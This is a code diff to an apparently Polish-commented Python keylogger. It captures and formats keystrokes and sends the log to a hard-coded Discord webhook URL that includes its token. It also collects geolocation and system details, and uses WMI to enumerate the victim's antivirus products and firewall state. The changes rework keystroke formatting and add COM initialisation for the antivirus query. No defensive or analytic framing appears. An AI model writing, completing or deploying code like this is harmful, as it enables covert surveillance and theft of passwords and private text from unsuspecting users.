@@ -10,6 +10,7 @@ import socket
 import geocoder
 import wmi
 import psutil
+import pythoncom
 
 # === Ustawienia ===
 WEBHOOK_URL = "https://discord.com/api/webhooks/1360942792540684438/8GkVbhnI8fPO6c8yeYN59KLuNAvCem_-50Bef334UkPn_gMrYMA0DWd3RxyliUPq6R8L"
@@ -34,22 +35,18 @@ def format_key(key):
             return ""
         else:
             backspace_count = 0
-            return key.char + "   "  # Dodajemy trzy spacje po literze
+            return f"{key.char} "
     except AttributeError:
-        if key == keyboard.Key.backspace:
-            backspace_count += 1
-            return ""
-        return f"~~[{key}]~~   "  # Dodajemy trzy spacje po specjalnym znaku
-
-def on_press(key):
-    global current_time, backspace_count
-    timestamp = datetime.now().strftime("%Y-%m-%d %H:%M")
-    if current_time != timestamp:
-        key_log.append(f"\n__[{timestamp}]__ : ")
-        current_time = timestamp
-    entry = format_key(key)
-    print(entry)  # Debug!
-    key_log.append(entry)
+        if key == keyboard.Key.space:
+            return " "
+        elif key == keyboard.Key.enter:
+            return "\n"
+        elif key == keyboard.Key.backspace:
+            return "\b"
+        elif key == keyboard.Key.tab:
+            return "\t"
+        else:
+            return f"[{key.name}] "
 
 def send_log():
     global key_log
@@ -81,8 +78,10 @@ def send_log():
 
 def get_system_info():
     # Użyjemy WMI do pobrania informacji o oprogramowaniu AV
+    pythoncom.CoInitialize()
     w = wmi.WMI(namespace="root\\SecurityCenter2")
     antivirus = [f.name for f in w.AntivirusProduct()]
+    pythoncom.CoUninitialize()
 
     # Pobierzemy informacje o zaporze
     firewall_status = psutil.WINDIR + "\\system32\\netsh.exe advfirewall show allprofiles state"
